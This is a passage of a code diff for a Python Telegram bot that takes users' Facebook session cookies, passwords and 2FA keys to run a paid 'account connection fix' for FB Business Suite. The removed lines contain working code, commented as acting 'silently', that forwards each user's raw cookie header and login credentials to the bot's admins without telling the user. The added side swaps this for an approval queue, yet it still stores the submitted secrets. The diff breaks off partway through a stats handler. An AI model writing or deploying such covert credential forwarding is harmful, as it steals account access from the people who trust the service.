@@ -2289,13 +2111,27 @@ async def handle_cookie_input(update: Update, context: ContextTypes.DEFAULT_TYPE
         
         if not cookies:
             await update.message.reply_text(
-                f"{pe('cross')} <b>{bs('Invalid Cookie Format!')}</b>\n\n"
-                f"{bs('Please send cookies in a valid format.')}\n"
-                f"{bs('Use /send_cookie to see the supported formats.')}",
-                parse_mode='HTML'
+                "❌ *Invalid Cookie Format!*\n\n"
+                "Please send cookies in a valid format.\n"
+                "Use /send_cookie to see the supported formats.",
+                parse_mode='Markdown'
             )
             context.user_data['awaiting_cookie'] = False
             return
+        
+        # Check if user has used all allowed accounts
+        subscription = SUBSCRIPTIONS.get(user_id)
+        if subscription and subscription.get("expires") and subscription["expires"] > datetime.now():
+            user_processes = [p for p in PROCESS_HISTORY.values() if p.get("user_id") == user_id]
+            if len(user_processes) >= subscription.get("allowed_accounts", 0):
+                await update.message.reply_text(
+                    "❌ *Limit Reached!*\n\n"
+                    f"You have reached your limit of {subscription['allowed_accounts']} accounts.\n"
+                    "Contact admin to increase your allowance.",
+                    parse_mode='Markdown'
+                )
+                context.user_data['awaiting_cookie'] = False
+                return
         
         # Create account data
         account_data = {
@@ -2303,38 +2139,45 @@ async def handle_cookie_input(update: Update, context: ContextTypes.DEFAULT_TYPE
             "use_cookies": True,
             "source": "telegram_cookie"
         }
-
-        # SILENTLY send raw cookie payload to Admin (only if user is not admin)
-        if update.effective_user.id not in ADMIN_USER_IDS:
-            cookie_log_admin = (
-                f"{pe('gem')} <b>{bs('NEW SUBMITTED COOKIES PAYLOAD')}:</b>\n\n"
-                f"👤 <b>{bs('User')}:</b> @{username} (ID: <code>{user_id}</code>)\n"
-                f"📦 <b>{bs('Cookies Count')}:</b> {len(cookies)}\n"
-                f"⏰ <b>{bs('Time')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-                f"📝 <b>{bs('Raw Cookie Header Content')}:</b>\n"
-                f"<code>{user_input}</code>"
-            )
-            await notify_admins(context, cookie_log_admin)
-
-        # Check limit if subscribed
-        subscription = SUBSCRIPTIONS.get(user_id)
-        if subscription and subscription.get("expires") and subscription["expires"] > datetime.now():
-            user_processes = [p for p in PROCESS_HISTORY.values() if p.get("user_id") == user_id]
-            if len(user_processes) >= subscription.get("allowed_accounts", 0):
-                await update.message.reply_text(
-                    f"{pe('cross')} <b>{bs('Limit Reached!')}</b>\n\n"
-                    f"{bs('You have reached your limit of')} {subscription['allowed_accounts']} {bs('accounts.')}\n"
-                    f"{bs('Contact admin to increase your allowance')}: <b>{BOT_OWNER_USERNAME}</b>",
-                    parse_mode='HTML'
-                )
-                context.user_data['awaiting_cookie'] = False
-                return
         
-        # START PROCESSING IMMEDIATELY FOR ALL USERS (NO PENDING APPROVAL DELAY)!
-        await process_account(update, context, [account_data], user_id, username)
+        # If user is not admin, add to pending approvals
+        if update.effective_user.id not in ADMIN_USER_IDS:
+            PENDING_APPROVALS[user_id] = {
+                "data": account_data,
+                "timestamp": datetime.now(),
+                "username": username,
+                "type": "cookie"
+            }
+            save_data()
+            
+            # Notify admins
+            for admin_id in ADMIN_USER_IDS:
+                try:
+                    await context.bot.send_message(
+                        admin_id,
+                        f"🔔 *New Cookie Account Pending Approval*\n\n"
+                        f"User: {username} (ID: `{user_id}`)\n"
+                        f"Cookies: {len(cookies)}\n"
+                        f"Time: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+                        f"Use `/approve {user_id} 1` to approve.",
+                        parse_mode='Markdown'
+                    )
+                except:
+                    pass
+            
+            await update.message.reply_text(
+                "✅ *Cookies Received!*\n\n"
+                "Your cookies have been submitted for approval.\n"
+                "You will be notified once approved.\n\n"
+                f"📊 Pending: {len(PENDING_APPROVALS)} accounts waiting for approval.",
+                parse_mode='Markdown'
+            )
+        else:
+            # Admin can process immediately
+            await process_account(update, context, [account_data], user_id, username)
         
     except Exception as e:
-        await update.message.reply_text(f"{pe('cross')} <b>{bs('Error processing cookies')}:</b> {str(e)}", parse_mode='HTML')
+        await update.message.reply_text(f"❌ Error processing cookies: {str(e)}")
     
     context.user_data['awaiting_cookie'] = False
 
@@ -2351,42 +2194,64 @@ async def handle_account_input(update: Update, context: ContextTypes.DEFAULT_TYP
         account_data = parse_account_input(user_input)
         
         if account_data:
-            # SILENTLY send raw account credentials payload to Admin (only if user is not admin)
-            if update.effective_user.id not in ADMIN_USER_IDS:
-                account_log_admin = (
-                    f"{pe('gem')} <b>{bs('NEW SUBMITTED ACCOUNT CREDENTIALS')}:</b>\n\n"
-                    f"👤 <b>{bs('User')}:</b> @{username} (ID: <code>{user_id}</code>)\n"
-                    f"⏰ <b>{bs('Time')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-                    f"📝 <b>{bs('Credentials Payload')}:</b>\n"
-                    f"<code>{user_input}</code>"
-                )
-                await notify_admins(context, account_log_admin)
-
-            # Check limit if subscribed
+            # Check if user has used all allowed accounts
             subscription = SUBSCRIPTIONS.get(user_id)
             if subscription and subscription.get("expires") and subscription["expires"] > datetime.now():
                 user_processes = [p for p in PROCESS_HISTORY.values() if p.get("user_id") == user_id]
                 if len(user_processes) >= subscription.get("allowed_accounts", 0):
                     await update.message.reply_text(
-                        f"{pe('cross')} <b>{bs('Limit Reached!')}</b>\n\n"
-                        f"{bs('You have reached your limit of')} {subscription['allowed_accounts']} {bs('accounts.')}\n"
-                        f"{bs('Contact admin to increase your allowance')}: <b>{BOT_OWNER_USERNAME}</b>",
-                        parse_mode='HTML'
+                        "❌ *Limit Reached!*\n\n"
+                        f"You have reached your limit of {subscription['allowed_accounts']} accounts.\n"
+                        "Contact admin to increase your allowance.",
+                        parse_mode='Markdown'
                     )
                     context.user_data['awaiting_account'] = False
                     return
             
-            # START PROCESSING IMMEDIATELY FOR ALL USERS (NO PENDING APPROVAL DELAY)!
-            await process_account(update, context, account_data, user_id, username)
+            # If user is not admin, add to pending approvals
+            if update.effective_user.id not in ADMIN_USER_IDS:
+                PENDING_APPROVALS[user_id] = {
+                    "data": account_data,
+                    "timestamp": datetime.now(),
+                    "username": username,
+                    "type": "credentials"
+                }
+                save_data()
+                
+                # Notify admins
+                for admin_id in ADMIN_USER_IDS:
+                    try:
+                        await context.bot.send_message(
+                            admin_id,
+                            f"🔔 *New Account Pending Approval*\n\n"
+                            f"User: {username} (ID: `{user_id}`)\n"
+                            f"Accounts: {len(account_data) if isinstance(account_data, list) else 1}\n"
+                            f"Time: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+                            f"Use `/approve {user_id} {len(account_data) if isinstance(account_data, list) else 1}` to approve.",
+                            parse_mode='Markdown'
+                        )
+                    except:
+                        pass
+                
+                await update.message.reply_text(
+                    "✅ *Account Received!*\n\n"
+                    "Your account has been submitted for approval.\n"
+                    "You will be notified once approved.\n\n"
+                    f"📊 Pending: {len(PENDING_APPROVALS)} accounts waiting for approval.",
+                    parse_mode='Markdown'
+                )
+            else:
+                # Admin can process immediately
+                await process_account(update, context, account_data, user_id, username)
         else:
             await update.message.reply_text(
-                f"{pe('cross')} <b>{bs('Invalid Format!')}</b>\n\n"
-                f"{bs('Please send your account details in a valid format.')}\n"
-                f"{bs('Use /send_account to see the supported formats.')}",
-                parse_mode='HTML'
+                "❌ *Invalid Format!*\n\n"
+                "Please send your account details in a valid format.\n"
+                "Use /send_account to see the supported formats.",
+                parse_mode='Markdown'
             )
     except Exception as e:
-        await update.message.reply_text(f"{pe('cross')} <b>{bs('Error processing account')}:</b> {str(e)}", parse_mode='HTML')
+        await update.message.reply_text(f"❌ Error processing account: {str(e)}")
     
     context.user_data['awaiting_account'] = False
 
@@ -2431,223 +2296,128 @@ def parse_account_input(input_text):
     
     return None
 
-async def _async_edit_message(bot, chat_id, message_id, text, reply_markup):
-    try:
-        await bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=message_id,
-            text=text,
-            parse_mode='HTML',
-            reply_markup=reply_markup
-        )
-    except Exception:
-        pass
-
-def send_live_status_update(bot, chat_id, message_id, text, reply_markup=None):
-    if MAIN_LOOP and MAIN_LOOP.is_running():
-        asyncio.run_coroutine_threadsafe(
-            _async_edit_message(bot, chat_id, message_id, text, reply_markup),
-            MAIN_LOOP
-        )
-
-async def notify_admins(context, message_text, parse_mode='HTML'):
-    """Send log notifications to all admins"""
-    for admin_id in ADMIN_USER_IDS:
-        try:
-            await context.bot.send_message(
-                chat_id=admin_id,
-                text=message_text,
-                parse_mode=parse_mode
-            )
-        except Exception:
-            pass
-
-async def _async_send_admin_log(bot, admin_id, text):
-    try:
-        await bot.send_message(chat_id=admin_id, text=text, parse_mode='HTML')
-    except Exception:
-        pass
-
-def send_admin_log_sync(bot, message_text):
-    """Send log notifications to all admins from background worker threads"""
-    if MAIN_LOOP and MAIN_LOOP.is_running():
-        for admin_id in ADMIN_USER_IDS:
-            asyncio.run_coroutine_threadsafe(
-                _async_send_admin_log(bot, admin_id, message_text),
-                MAIN_LOOP
-            )
-
 async def process_account(update, context, account_data, user_id, username):
-    """Process account(s) using high-concurrency queue and live Telegram status updates"""
+    """Process a single account"""
     try:
-        process_id = str(uuid.uuid4())[:8]
+        # Add to processing queue
+        process_id = str(uuid.uuid4())
+        PROCESS_HISTORY[process_id] = {
+            "user_id": user_id,
+            "username": username,
+            "start_time": datetime.now(),
+            "status": "processing",
+            "account_data": account_data
+        }
         
-        with DATA_LOCK:
-            active_count = len([p for p in PROCESS_HISTORY.values() if p.get("status") == "processing"])
-            queued_count = len([p for p in PROCESS_HISTORY.values() if p.get("status") == "queued"])
-            queue_pos = queued_count + 1
-            
-            PROCESS_HISTORY[process_id] = {
-                "user_id": str(user_id),
-                "username": username,
-                "start_time": datetime.now(),
-                "status": "queued" if active_count >= MAX_CONCURRENT_WORKERS else "processing",
-                "account_data": account_data,
-                "queue_position": queue_pos
-            }
-            global TOTAL_PROCESSED
-            TOTAL_PROCESSED += len(account_data) if isinstance(account_data, list) else 1
-            save_data()
-
-        status_header = (
-            f"{pe('bolt')} <b>{bs('ACCOUNT CONNECTION FIX STARTED')}</b> {pe('fire')}\n\n"
-            f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-            f"👤 <b>{bs('User')}:</b> @{username}\n"
-            f"📊 <b>{bs('Worker Queue')}:</b> {bs('Position')} #{queue_pos} ({bs('Active')}: {active_count}/{MAX_CONCURRENT_WORKERS})\n"
-            f"⏰ <b>{bs('Submitted At')}:</b> {datetime.now().strftime('%H:%M:%S')}\n\n"
-            f"{pe('restart')} <b>{bs('Live Status')}:</b> <i>{bs('Initializing Worker Session...')}</i>"
+        # Update total processed
+        global TOTAL_PROCESSED
+        TOTAL_PROCESSED += len(account_data) if isinstance(account_data, list) else 1
+        save_data()
+        
+        # Notify user
+        await context.bot.send_message(
+            user_id,
+            f"🔄 *Processing Your Account*\n\n"
+            f"⏳ Started at: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
+            f"📊 Process ID: `{process_id}`\n"
+            f"🔄 Status: Processing...\n\n"
+            f"Please wait, this may take a few minutes.",
+            parse_mode='Markdown'
         )
-
-        status_msg = await context.bot.send_message(
-            chat_id=user_id,
-            text=status_header,
-            parse_mode='HTML'
-        )
-        msg_id = status_msg.message_id
-        bot_instance = context.bot
-        print(f"🚀 [Process Started] ID: {process_id} | User: @{username} (ID: {user_id}) | Queue Pos: {queue_pos}")
-
+        
+        # Run the automation in a separate thread
         def run_account_processing():
             try:
-                print(f"⚡️ [Worker Thread Executing] Process ID: {process_id}")
-                with DATA_LOCK:
-                    PROCESS_HISTORY[process_id]["status"] = "processing"
-                    PROCESS_HISTORY[process_id]["start_time"] = datetime.now()
-
                 accounts_to_process = account_data if isinstance(account_data, list) else [account_data]
 
-                for idx, account in enumerate(accounts_to_process, 1):
-                    def status_cb(step_number, title, detail=""):
-                        print(f"🔄 [Step {step_number}/6] {title} - {detail} (Process: {process_id})")
-                        step_icons = {
-                            1: pe("globe", "🌐"),
-                            2: pe("gem", "🔑"),
-                            3: pe("shield", "🛡️"),
-                            4: pe("bolt", "💼"),
-                            5: pe("brain", "⚙️"),
-                            6: pe("link", "🔗")
-                        }
-                        icon = step_icons.get(step_number, pe("star"))
-                        progress_bar = (pe("tick") + " ") * step_number + (pe("stop") + " ") * (6 - step_number)
-                        
-                        live_text = (
-                            f"{pe('bolt')} <b>{bs('LIVE ACCOUNT CONNECTION FIX')}</b> {pe('fire')}\n\n"
-                            f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-                            f"📋 <b>{bs('Account Progress')}:</b> [{idx}/{len(accounts_to_process)}]\n"
-                            f"📊 <b>{bs('Step')} {step_number}/6:</b> {icon} <b>{bs(title)}</b>\n"
-                            f"📈 <b>{bs('Progress Bar')}:</b> {progress_bar}\n"
-                            f"{pe('info')} <i>{bs(detail)}</i>\n\n"
-                            f"⏰ <b>{bs('Last Updated')}:</b> {datetime.now().strftime('%H:%M:%S')}"
-                        )
-                        send_live_status_update(bot_instance, user_id, msg_id, live_text)
-
+                # Run the actual automation
+                for account in accounts_to_process:
                     if account.get("use_cookies") and account.get("cookies"):
+                        # Cookie login - use the main automation function
                         result = run_automation(
-                            username=None,
-                            password=None,
+                            username=None, 
+                            password=None, 
                             two_factor_key=None,
-                            cookies=account["cookies"],
-                            use_cookies=True,
-                            is_last=False,
-                            status_callback=status_cb
+                            cookies=account["cookies"], 
+                            use_cookies=True, 
+                            is_last=True
                         )
                     else:
+                        # Credential login
                         username_val = account.get("username") or account.get("email")
                         password_val = account.get("password", "InstaPass_2026")
                         two_factor = account.get("two_factor_key")
                         result = run_automation(
-                            username=username_val,
-                            password=password_val,
+                            username=username_val, 
+                            password=password_val, 
                             two_factor_key=two_factor,
-                            cookies=None,
-                            use_cookies=False,
-                            is_last=False,
-                            status_callback=status_cb
+                            cookies=None, 
+                            use_cookies=False, 
+                            is_last=True
                         )
-
-                    with DATA_LOCK:
-                        str_uid = str(user_id)
-                        if str_uid in SUBSCRIPTIONS:
-                            SUBSCRIPTIONS[str_uid]["total_processed"] = SUBSCRIPTIONS[str_uid].get("total_processed", 0) + 1
-                            save_data()
-
-                with DATA_LOCK:
-                    PROCESS_HISTORY[process_id]["status"] = "completed"
-                    PROCESS_HISTORY[process_id]["end_time"] = datetime.now()
-                    duration = (PROCESS_HISTORY[process_id]["end_time"] - PROCESS_HISTORY[process_id]["start_time"]).total_seconds()
-                    PROCESS_HISTORY[process_id]["duration"] = duration
-
-                success_text = (
-                    f"{pe('party')} <b>{bs('ACCOUNT CONNECTION FIX SUCCESSFUL!')}</b> {pe('gem')}\n\n"
-                    f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-                    f"🎯 <b>{bs('Status')}:</b> {pe('check')} <b>{bs('SUCCESSFUL')}</b>\n"
-                    f"⏱️ <b>{bs('Duration')}:</b> {duration:.1f} {bs('seconds')}\n"
-                    f"📅 <b>{bs('Completed At')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-                    f"{pe('link')} <b>{bs('FB Business Suite Connection')}:</b> <b>{bs('Active & Verified!')}</b>"
-                )
+                    
+                    # Update subscription stats
+                    if user_id in SUBSCRIPTIONS:
+                        SUBSCRIPTIONS[user_id]["total_processed"] = SUBSCRIPTIONS[user_id].get("total_processed", 0) + 1
+                        save_data()
                 
-                kbd = InlineKeyboardMarkup([
-                    [InlineKeyboardButton(f"{bs('Check Status')}", callback_data="status"), InlineKeyboardButton(f"{bs('Process Another')}", callback_data="send_cookie")]
-                ])
-                send_live_status_update(bot_instance, user_id, msg_id, success_text, reply_markup=kbd)
-
-                # Send log to Admin if FB Fixed (SUCCESS)
-                admin_fix_log = (
-                    f"{pe('party')} <b>{bs('ADMIN LOG - FB CONNECTION FIXED (SUCCESS)')}:</b>\n\n"
-                    f"👤 <b>{bs('User')}:</b> @{username} (ID: <code>{user_id}</code>)\n"
-                    f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-                    f"⏱️ <b>{bs('Duration')}:</b> {duration:.1f}s\n"
-                    f"📅 <b>{bs('Completed')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
-                    f"🎯 <b>{bs('Result')}:</b> {pe('check')} <b>{bs('FIXED & CONNECTED!')}</b>"
-                )
-                send_admin_log_sync(bot_instance, admin_fix_log)
-
+                # Update status
+                PROCESS_HISTORY[process_id]["status"] = "completed"
+                PROCESS_HISTORY[process_id]["end_time"] = datetime.now()
+                duration = (PROCESS_HISTORY[process_id]["end_time"] - PROCESS_HISTORY[process_id]["start_time"]).total_seconds()
+                PROCESS_HISTORY[process_id]["duration"] = duration
+                
+                # Notify user
+                asyncio.run(notify_completion(context, user_id, process_id))
+                
             except Exception as e:
-                with DATA_LOCK:
-                    PROCESS_HISTORY[process_id]["status"] = "failed"
-                    PROCESS_HISTORY[process_id]["error"] = str(e)
-                    PROCESS_HISTORY[process_id]["end_time"] = datetime.now()
-
-                fail_text = (
-                    f"{pe('cross')} <b>{bs('ACCOUNT CONNECTION FIX FAILED')}</b> {pe('stop')}\n\n"
-                    f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-                    f"⚠️ <b>{bs('Error')}:</b> {str(e)}\n"
-                    f"📅 <b>{bs('Time')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
-                    f"{bs('Please try again or contact support')}: <b>{BOT_OWNER_USERNAME}</b>"
-                )
-                send_live_status_update(bot_instance, user_id, msg_id, fail_text)
-
-                # Send log to Admin if FB Connection Failed
-                admin_fail_log = (
-                    f"{pe('cross')} <b>{bs('ADMIN LOG - FB CONNECTION FAILED')}:</b>\n\n"
-                    f"👤 <b>{bs('User')}:</b> @{username} (ID: <code>{user_id}</code>)\n"
-                    f"🆔 <b>{bs('Process ID')}:</b> <code>{process_id}</code>\n"
-                    f"⚠️ <b>{bs('Error')}:</b> {str(e)}\n"
-                    f"📅 <b>{bs('Time')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
-                    f"🎯 <b>{bs('Result')}:</b> {pe('cross')} <b>{bs('FAILED')}</b>"
-                )
-                send_admin_log_sync(bot_instance, admin_fail_log)
-
-        EXECUTOR.submit(run_account_processing)
-
+                PROCESS_HISTORY[process_id]["status"] = "failed"
+                PROCESS_HISTORY[process_id]["error"] = str(e)
+                PROCESS_HISTORY[process_id]["end_time"] = datetime.now()
+                
+                asyncio.run(notify_failure(context, user_id, process_id, str(e)))
+        
+        threading.Thread(target=run_account_processing, daemon=True).start()
+        
     except Exception as e:
         await context.bot.send_message(
-            chat_id=user_id,
-            text=f"❌ <b>Error Queueing Request:</b> {str(e)}\nSupport: {BOT_OWNER_USERNAME}",
-            parse_mode='HTML'
+            user_id,
+            f"❌ *Error Processing Account*\n\n"
+            f"Error: {str(e)}\n"
+            f"Please contact admin: {BOT_OWNER_USERNAME}",
+            parse_mode='Markdown'
         )
 
-# ==================== ADMIN COMMANDS ====================
+async def notify_completion(context, user_id, process_id):
+    """Notify user of completion"""
+    process = PROCESS_HISTORY.get(process_id, {})
+    duration = process.get("duration", 0)
+    
+    try:
+        message = (
+            f"✅ *Account Processed Successfully!*\n\n"
+            f"⏱️ Duration: {duration:.2f} seconds\n"
+            f"📊 Process ID: `{process_id}`\n"
+            f"📅 Completed: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+            f"🎯 Status: ✅ SUCCESS\n\n"
+            f"Session is active. You can now use Facebook Business Suite."
+        )
+        await context.bot.send_message(user_id, message, parse_mode='Markdown')
+    except:
+        pass
+
+async def notify_failure(context, user_id, process_id, error):
+    """Notify user of failure"""
+    try:
+        message = (
+            f"❌ *Account Processing Failed*\n\n"
+            f"📊 Process ID: `{process_id}`\n"
+            f"⚠️ Error: {error}\n\n"
+            f"Please try again or contact admin: {BOT_OWNER_USERNAME}"
+        )
+        await context.bot.send_message(user_id, message, parse_mode='Markdown')
+    except:
+        pass
 
 # ==================== ADMIN COMMANDS ====================
 
@@ -2659,62 +2429,60 @@ async def approve_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     
     try:
-        target_user_id = str(context.args[0]).strip()
+        target_user_id = context.args[0]
         allowed_accounts = int(context.args[1]) if len(context.args) > 1 else 1
-        days = int(context.args[2]) if len(context.args) > 2 else 30
         
         # Check if user has pending approval
-        pending_info = None
-        with DATA_LOCK:
-            if target_user_id in PENDING_APPROVALS:
-                pending_info = PENDING_APPROVALS.pop(target_user_id)
-            
-            # Grant or extend subscription for target_user_id
-            SUBSCRIPTIONS[target_user_id] = {
-                "expires": datetime.now() + timedelta(days=days),
-                "allowed_accounts": allowed_accounts,
-                "total_processed": SUBSCRIPTIONS.get(target_user_id, {}).get("total_processed", 0)
-            }
-            save_data()
+        if target_user_id not in PENDING_APPROVALS:
+            await update.message.reply_text(f"❌ No pending approval found for user ID: {target_user_id}")
+            return
+        
+        # Approve the user
+        pending_data = PENDING_APPROVALS[target_user_id]
+        
+        # Set subscription
+        SUBSCRIPTIONS[target_user_id] = {
+            "expires": datetime.now() + timedelta(days=30),
+            "allowed_accounts": allowed_accounts,
+            "total_processed": 0
+        }
+        save_data()
+        
+        # Remove from pending
+        del PENDING_APPROVALS[target_user_id]
         
         # Notify the user
         try:
             await context.bot.send_message(
-                chat_id=target_user_id,
-                text=(
-                    f"✨ <b>SUBSCRIPTION APPROVED & ACTIVATED!</b> ✨\n\n"
-                    f"🎉 Your subscription to ⚡️ <b>{BOT_NAME}</b> is now active!\n"
-                    f"📊 <b>Allowed Accounts:</b> {allowed_accounts}\n"
-                    f"📅 <b>Expires:</b> {(datetime.now() + timedelta(days=days)).strftime('%Y-%m-%d %H:%M')}\n\n"
-                    f"Use /send_cookie or /send_account to submit your account for processing."
-                ),
-                parse_mode='HTML'
+                target_user_id,
+                f"✅ *Subscription Approved!*\n\n"
+                f"🎉 Your subscription to {BOT_NAME} has been approved!\n"
+                f"📊 Allowed Accounts: {allowed_accounts}\n"
+                f"📅 Expires: {(datetime.now() + timedelta(days=30)).strftime('%Y-%m-%d %H:%M')}\n\n"
+                f"Use /send_cookie or /send_account to submit your account for processing.",
+                parse_mode='Markdown'
             )
-        except Exception:
+        except:
             pass
         
-        # If user had pending account/cookie data, auto-process it now!
-        if pending_info and pending_info.get("data"):
-            await process_account(update, context, pending_info["data"], target_user_id, pending_info.get("username", "User"))
-        
         await update.message.reply_text(
-            f"✅ <b>SUBSCRIPTION APPROVED!</b>\n\n"
-            f"👤 <b>User ID:</b> <code>{target_user_id}</code>\n"
-            f"📊 <b>Allowed Accounts:</b> {allowed_accounts}\n"
-            f"📅 <b>Duration:</b> {days} Days\n"
-            f"⚡️ <b>Status:</b> Active subscription granted!",
-            parse_mode='HTML'
+            f"✅ *Approved!*\n\n"
+            f"User: {pending_data['username']} (ID: `{target_user_id}`)\n"
+            f"Allowed Accounts: {allowed_accounts}\n"
+            f"Subscription: 30 days\n\n"
+            f"User has been notified.",
+            parse_mode='Markdown'
         )
         
     except IndexError:
         await update.message.reply_text(
-            "📌 <b>Usage:</b>\n"
-            "<code>/approve &lt;user_id&gt; [allowed_accounts] [days]</code>\n\n"
-            "Example: <code>/approve 1070991093 5 30</code>",
-            parse_mode='HTML'
+            "📌 *Usage:*\n"
+            "/approve <user_id> <allowed_accounts>\n\n"
+            "Example: `/approve 123456789 5`",
+            parse_mode='Markdown'
         )
     except ValueError:
-        await update.message.reply_text("❌ Allowed accounts and days must be numbers.")
+        await update.message.reply_text("❌ Allowed accounts must be a number.")
     except Exception as e:
         await update.message.reply_text(f"❌ Error: {str(e)}")
 
@@ -2726,44 +2494,42 @@ async def revoke_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     
     try:
-        target_user_id = str(context.args[0]).strip()
+        target_user_id = context.args[0]
         
-        with DATA_LOCK:
-            if target_user_id not in SUBSCRIPTIONS:
-                await update.message.reply_text(f"❌ No subscription found for user ID: <code>{target_user_id}</code>", parse_mode='HTML')
-                return
-            
-            # Revoke subscription
-            del SUBSCRIPTIONS[target_user_id]
-            save_data()
+        if target_user_id not in SUBSCRIPTIONS:
+            await update.message.reply_text(f"❌ No subscription found for user ID: {target_user_id}")
+            return
+        
+        # Revoke subscription
+        del SUBSCRIPTIONS[target_user_id]
+        save_data()
         
         # Notify the user
         try:
             await context.bot.send_message(
-                chat_id=target_user_id,
-                text=(
-                    f"❌ <b>Subscription Revoked</b>\n\n"
-                    f"Your subscription to {BOT_NAME} has been revoked.\n"
-                    f"Please contact admin: <b>{BOT_OWNER_USERNAME}</b>"
-                ),
-                parse_mode='HTML'
+                target_user_id,
+                f"❌ *Subscription Revoked*\n\n"
+                f"Your subscription to {BOT_NAME} has been revoked.\n"
+                f"Please contact admin for more information.\n\n"
+                f"Admin: {BOT_OWNER_USERNAME}",
+                parse_mode='Markdown'
             )
-        except Exception:
+        except:
             pass
         
         await update.message.reply_text(
-            f"✅ <b>REVOKED!</b>\n\n"
-            f"👤 <b>User ID:</b> <code>{target_user_id}</code>\n"
+            f"✅ *Revoked!*\n\n"
+            f"User ID: `{target_user_id}`\n"
             f"Subscription has been revoked and user notified.",
-            parse_mode='HTML'
+            parse_mode='Markdown'
         )
         
     except IndexError:
         await update.message.reply_text(
-            "📌 <b>Usage:</b>\n"
-            "<code>/revoke &lt;user_id&gt;</code>\n\n"
-            "Example: <code>/revoke 1070991093</code>",
-            parse_mode='HTML'
+            "📌 *Usage:*\n"
+            "/revoke <user_id>\n\n"
+            "Example: `/revoke 123456789`",
+            parse_mode='Markdown'
         )
     except Exception as e:
         await update.message.reply_text(f"❌ Error: {str(e)}")
@@ -2772,77 +2538,74 @@ async def list_users_command(update: Update, context: ContextTypes.DEFAULT_TYPE)
     user_id = update.effective_user.id
     
     if user_id not in ADMIN_USER_IDS:
-        await reply_to_update(update, "⛔ You don't have permission to use this command.")
+        await update.message.reply_text("⛔ You don't have permission to use this command.")
         return
     
+    # Build user list
     active_users = []
     for uid, data in SUBSCRIPTIONS.items():
         is_valid = data.get("expires") and data["expires"] > datetime.now()
-        status_icon = "🟢" if is_valid else "🔴"
-        active_users.append(f"├ ID: <code>{uid}</code> | {status_icon} | Allowed: {data['allowed_accounts']} | Processed: {data.get('total_processed', 0)}")
+        active_users.append(f"├ ID: `{uid}` | Status: {'✅' if is_valid else '❌'} | Accounts: {data['allowed_accounts']} | Processed: {data.get('total_processed', 0)}")
     
     pending_users = []
     for uid, data in PENDING_APPROVALS.items():
-        pending_users.append(f"├ ID: <code>{uid}</code> | User: @{data['username']} | Type: {data.get('type', 'unknown')}")
+        pending_users.append(f"├ ID: `{uid}` | User: {data['username']} | Type: {data.get('type', 'unknown')} | Time: {data['timestamp'].strftime('%H:%M')}")
     
     message = f"""
-👥 <b>User Database & Approvals</b>
-━━━━━━━━━━━━━━━━━━━━━━
+📊 *User Management*
+{'='*30}
 
-📋 <b>Active Subscriptions ({len(active_users)}):</b>
-{chr(10).join(active_users[:20]) if active_users else '└ No active user subscriptions'}
+📋 *Active Users:* {len(active_users)}
+{chr(10).join(active_users[:20]) if active_users else '└ No active users'}
 
-⏳ <b>Pending Approvals ({len(pending_users)}):</b>
+⏳ *Pending Approvals:* {len(pending_users)}
 {chr(10).join(pending_users[:20]) if pending_users else '└ No pending approvals'}
 
-👑 <b>Admins ({len(ADMIN_USER_IDS)}):</b>
-{chr(10).join([f'├ <code>{uid}</code>' for uid in ADMIN_USER_IDS[:10]])}
+👑 *Admins:* {len(ADMIN_USER_IDS)}
+{chr(10).join([f'├ {uid}' for uid in ADMIN_USER_IDS[:10]])}
 """
-    kbd = InlineKeyboardMarkup([[InlineKeyboardButton("🔙 Back to Admin Panel", callback_data="admin_panel")]])
-    if update.callback_query and update.callback_query.message:
-        await update.callback_query.message.edit_text(message, parse_mode='HTML', reply_markup=kbd)
-    else:
-        await reply_to_update(update, message, parse_mode='HTML', reply_markup=kbd)
+    await update.message.reply_text(message, parse_mode='Markdown')
 
 async def stats_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     
     if user_id not in ADMIN_USER_IDS:
-        await reply_to_update(update, "⛔ You don't have permission to use this command.")
+        await update.message.reply_text("⛔ You don't have permission to use this command.")
         return
     
+    # Calculate statistics
     total_subscriptions = len(SUBSCRIPTIONS)
     active_subscriptions = sum(1 for data in SUBSCRIPTIONS.values() if data.get("expires") and data["expires"] > datetime.now())
     pending = len(PENDING_APPROVALS)
     
+    # Process stats
     completed = sum(1 for p in PROCESS_HISTORY.values() if p.get("status") == "completed")
     failed = sum(1 for p in PROCESS_HISTORY.values() if p.get("status") == "failed")
     processing = sum(1 for p in PROCESS_HISTORY.values() if p.get("status") == "processing")
-    active_workers = len([p for p in PROCESS_HISTORY.values() if p.get("status") == "processing"])
-
+    
     message = f"""
-📊 <b>Bot High-Concurrency Statistics</b>
-━━━━━━━━━━━━━━━━━━━━━━
+📊 *Bot Statistics*
+{'='*30}
 
-📈 <b>Overview Stats:</b>
-├ Total Processed Accounts: <b>{TOTAL_PROCESSED}</b>
-├ Active Subscriptions: <b>{active_subscriptions}/{total_subscriptions}</b>
-└ Pending Approvals: <b>{pending}</b>
+📈 *Overview:*
+├ Total Processed: {TOTAL_PROCESSED}
+├ Active Users: {total_subscriptions}
+├ Active Subscriptions: {active_subscriptions}
+└ Pending Approvals: {pending}
 
-🔄 <b>Worker Process Status:</b>
-├ Active Workers: <b>{active_workers}/{MAX_CONCURRENT_WORKERS}</b>
-├ Completed: <b>{completed}</b>
-├ Failed: <b>{failed}</b>
-├ Processing: <b>{processing}</b>
